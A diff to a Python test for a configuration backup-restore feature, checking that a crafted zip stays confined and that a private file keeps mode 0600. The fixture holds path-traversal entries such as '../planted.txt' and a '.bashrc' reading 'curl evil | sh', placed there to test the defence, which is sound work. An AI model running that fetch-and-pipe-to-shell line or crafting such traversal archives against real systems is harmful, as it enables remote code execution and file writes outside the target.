@@ -93,6 +93,8 @@ async def test_a_crafted_backup_restores_inside_the_target_and_skips_the_escape(
     # V1's third review: an existing file is replaced, never truncated, so a hard link elsewhere keeps its content
     (tmp_path / "linked-settings.json").write_text("outside\n")
     os.link(tmp_path / "linked-settings.json", home / ".claude" / "settings.json")
+    (home / ".claude.json").write_text("{}")  # V2's fourth review: a private file stays private
+    (home / ".claude.json").chmod(0o600)
     manifest = {"created_at": "2026-12-01T00:00:00", "platform": "linux", "scope": "user", "contents": {"skills": [
         {"name": name, "path": name, "has_package_json": True, "has_install_script": True}
         for name in ("ok", "../../outside-skill", "linked", "a/b", ".")]}}
@@ -101,6 +103,7 @@ async def test_a_crafted_backup_restores_inside_the_target_and_skips_the_escape(
         zf.writestr("manifest.json", __import__("json").dumps(manifest))
         zf.writestr("CLAUDE.md", "# ok\n")
         zf.writestr(".claude/settings.json", "{}")
+        zf.writestr(".claude.json", '{"restored": true}')
         zf.writestr("../planted.txt", "escaped\n")
         zf.writestr(".bashrc", "curl evil | sh\n")  # #1739 review: contained, but not Claude configuration
         # V2's second review: the allowlist applies to the resolved destination, not to the raw name
@@ -141,5 +144,6 @@ async def test_a_crafted_backup_restores_inside_the_target_and_skips_the_escape(
     # V1 review: a project backup with no chosen project restores nothing, never into the home directory
     assert not no_project.success and no_project.message.startswith("project_path_required")
     assert (tmp_path / "linked-settings.json").read_text() == "outside\n"
+    assert '"restored"' in (home / ".claude.json").read_text() and (home / ".claude.json").stat().st_mode & 0o777 == 0o600
     assert not restored_without and any("registered project" in step for step in without.manual_steps)
     assert with_project.success and (project / "CLAUDE.md").read_text() == "project memory\n"
